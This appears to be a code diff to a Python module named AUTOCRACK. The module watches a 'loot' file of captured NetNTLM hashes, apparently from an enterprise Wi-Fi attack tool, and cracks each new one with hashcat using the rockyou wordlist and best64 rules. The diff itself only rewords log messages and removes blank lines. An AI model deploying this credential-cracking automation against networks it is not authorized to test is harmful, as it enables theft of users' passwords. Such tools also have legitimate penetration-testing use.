@@ -9,16 +9,14 @@ LOOT_DIR = os.path.join(BASE_DIR, "loot")
 WORDLIST = "/usr/share/wordlists/rockyou.txt"
 RULES    = "/usr/share/hashcat/rules/best64.rule"
 
-
 def crack_hash(hash_line, mode=5500):
     hash_file = "/tmp/eapx_crack.txt"
 
     with open(hash_file, "w") as f:
         f.write(hash_line.strip() + "\n")
 
-    print(f"\n[AUTOCRACK] Cracking with mode {mode}...")
+    print(f"\n[AUTOCRACK] Firing hashcat (Mode: {mode}) on new hash...")
 
-    # Decompress rockyou if needed
     if not os.path.exists(WORDLIST) and os.path.exists(WORDLIST + ".gz"):
         subprocess.run(["gunzip", WORDLIST + ".gz"])
 
@@ -40,14 +38,14 @@ def crack_hash(hash_line, mode=5500):
                 f.write(line.strip() + "\n")
             return password
 
-    print("[*] Not cracked with current wordlist")
+    print("[*] Hash not cracked with current dictionary + rules.")
     return None
-
 
 def watch_and_crack(hash_file=None, interval=5):
     if hash_file is None:
         hash_file = os.path.join(LOOT_DIR, "hashes.txt")
-    print(f"\n[AUTOCRACK] Watching {hash_file} for new hashes...")
+        
+    print(f"\n[AUTOCRACK] Watching {hash_file} for captured handshakes...")
     seen = set()
 
     while True:
@@ -59,7 +57,7 @@ def watch_and_crack(hash_file=None, interval=5):
                     line = line.strip()
                     if line and line not in seen:
                         seen.add(line)
-                        print(f"[AUTOCRACK] New hash: {line[:60]}...")
+                        print(f"[AUTOCRACK] Captured new hash! Attempting to crack...")
                         mode = 5600 if ":::" in line else 5500
                         t = threading.Thread(
                             target=crack_hash,
